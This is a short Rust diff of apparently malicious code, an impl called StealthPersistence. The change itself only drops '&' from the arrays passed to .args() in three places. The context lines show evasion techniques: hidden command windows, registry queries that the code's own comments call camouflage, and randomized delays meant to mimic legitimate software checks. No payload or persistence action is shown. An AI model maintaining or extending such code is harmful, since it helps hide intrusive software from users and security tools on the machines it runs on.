@@ -155,7 +155,7 @@ impl StealthPersistence {
         
         // Simulate legitimate software checks
         let _ = hidden_cmd("cmd")
-            .args(&["/c", "ver"])
+            .args(["/c", "ver"])
             .output();
         
         sleep(Duration::from_millis(rng.gen_range(300..1200))).await;
@@ -229,7 +229,7 @@ impl StealthPersistence {
         // Perform some innocent registry reads first (camouflage)
         // Uses hidden_cmd to prevent visible CMD window flash
         let _ = crate::utils::hidden_cmd::hidden_cmd("reg")
-            .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"])
+            .args(["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"])
             .output();
         
         sleep(Duration::from_millis(rng.gen_range(500..1500))).await;
@@ -280,7 +280,7 @@ impl StealthPersistence {
         
         // More innocent registry queries
         let _ = crate::utils::hidden_cmd::hidden_cmd("reg")
-            .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer"])
+            .args(["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer"])
             .output();
         
         sleep(Duration::from_millis(rng.gen_range(400..1200))).await;
